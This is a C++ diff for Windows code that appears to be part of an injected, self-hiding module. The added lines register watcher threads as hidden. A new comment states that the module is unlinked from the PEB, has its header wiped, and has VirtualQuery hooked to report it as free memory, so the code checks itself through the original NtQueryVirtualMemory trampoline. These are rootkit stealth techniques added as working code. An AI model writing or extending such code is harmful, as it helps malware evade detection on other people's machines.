@@ -3,6 +3,8 @@
 #include "config.hpp"
 #include "crypto.hpp"
 #include "detlog.hpp"
+#include "probes.hpp"
+#include "state.hpp"
 #include "win.hpp"
 
 #include <atomic>
@@ -51,12 +53,19 @@ bool is_separator(wchar_t c) {
 }
 
 DWORD WINAPI watcher(LPVOID param) {
+    state::add_hidden_tid(GetCurrentThreadId());
     std::unique_ptr<WatchContext> ctx(static_cast<WatchContext*>(param));
     HANDLE stop = stop_event();
     for (uint32_t tick = 0; tick < WATCH_TICKS; ++tick) {
         if (stop && WaitForSingleObject(stop, WATCH_INTERVAL_MS) == WAIT_OBJECT_0) break;
         if (!stop) Sleep(WATCH_INTERVAL_MS);
-        if (!ctx->module || GetModuleHandleW(ctx->path) == nullptr) break;
+        // The module is unlinked from the PEB and its header wiped after load,
+        // so a loader lookup would fail on the very first tick. Ask the kernel
+        // directly through the original NtQueryVirtualMemory trampoline;
+        // VirtualQuery would be masked as MEM_FREE for our own hidden module.
+        if (!ctx->module || !probes::query_committed_raw(ctx->module)) {
+            break;
+        }
 
         uint8_t now[32]{};
         if (!crypto::sha256_file(ctx->path, now, nullptr)) continue;
@@ -174,6 +183,7 @@ void watch(void* module, const wchar_t* path) {
         delete ctx;
         return;
     }
+    state::add_hidden_tid(tid);
     CloseHandle(thread);
 }
 
